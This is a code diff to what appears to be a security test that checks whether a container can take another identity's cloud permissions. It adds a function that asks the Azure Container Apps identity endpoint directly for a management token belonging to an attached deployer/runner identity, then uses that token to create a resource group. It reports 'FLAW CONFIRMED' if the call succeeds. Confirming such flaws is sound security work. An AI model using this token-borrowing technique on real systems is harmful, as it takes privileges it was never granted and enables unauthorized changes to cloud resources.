@@ -3,6 +3,7 @@ import json
 import os
 import traceback
 import urllib.error
+import urllib.parse
 import urllib.request
 
 import test_suite
@@ -81,6 +82,30 @@ def _token_for_attached_identity(client_id=None, resource_id=None):
     return credential.get_token(MGMT_SCOPE).token
 
 
+def _raw_managed_identity_token(resource, client_id=None, mi_res_id=None):
+    """Ask the Container Apps identity endpoint directly for a token for a specific attached identity.
+    This is the lowest-level way the platform exposes identities, avoiding any SDK quirks.
+    Returns (token, None) on success or (None, error) on failure."""
+    endpoint = os.environ.get('IDENTITY_ENDPOINT')
+    header = os.environ.get('IDENTITY_HEADER')
+    if not endpoint or not header:
+        return None, 'IDENTITY_ENDPOINT/IDENTITY_HEADER not set in this container'
+    params = {'resource': resource, 'api-version': '2019-08-01'}
+    if client_id:
+        params['client_id'] = client_id          # prefer client id when known
+    elif mi_res_id:
+        params['mi_res_id'] = mi_res_id          # otherwise select by resource id
+    url = endpoint + '?' + urllib.parse.urlencode(params)
+    req = urllib.request.Request(url, headers={'X-IDENTITY-HEADER': header})
+    try:
+        with urllib.request.urlopen(req, timeout=30) as resp:
+            return json.loads(resp.read()).get('access_token'), None
+    except urllib.error.HTTPError as e:
+        return None, f"HTTP {e.code}: {e.read().decode('utf-8', 'replace')[:300]}"
+    except Exception as e:
+        return None, str(e)
+
+
 def _arm_create_resource_group(token, subscription_id, resource_group, location):
     """PUT a resource group through Azure Resource Manager and report the HTTP result."""
     url = (f'https://management.azure.com/subscriptions/{subscription_id}'
@@ -152,13 +177,18 @@ def test_create_resource_group(sofy, resource_group=None, location='eastus', rol
         own = _arm_create_resource_group(_token_for_own_identity(), subscription_id, resource_group, location)
     except Exception as e:
         own = f'no token: {e}'
-    try:
-        token = _token_for_attached_identity(target_client_id, target_resource_id)
-        target = _arm_create_resource_group(token, subscription_id, resource_group, location)
-    except Exception as e:
-        print(traceback.format_exc())
-        target = f'no token: {e}'
-    verdict = 'FLAW CONFIRMED' if target.startswith('HTTP 20') else 'not reproduced'
+    # Try to borrow the deployer/runner identity: first the raw identity endpoint, then the SDK as a fallback.
+    raw_token, raw_err = _raw_managed_identity_token('https://management.azure.com/',
+                                                     client_id=target_client_id, mi_res_id=target_resource_id)
+    if raw_token:
+        target = 'raw endpoint -> ' + _arm_create_resource_group(raw_token, subscription_id, resource_group, location)
+    else:
+        try:
+            sdk_token = _token_for_attached_identity(target_client_id, target_resource_id)
+            target = 'sdk -> ' + _arm_create_resource_group(sdk_token, subscription_id, resource_group, location)
+        except Exception as e:
+            target = f'no token (raw endpoint: {raw_err}) (sdk: {e})'
+    verdict = 'FLAW CONFIRMED' if 'HTTP 20' in target else 'not reproduced'
     extra = f' | discovered: {discovered}' if discovered else ''
     return (f'{verdict} | target identity: {target_client_id or target_resource_id} '
             f'| own identity (AZURE_CLIENT_ID): {own} | attached deployer/runner identity: {target}{extra}')
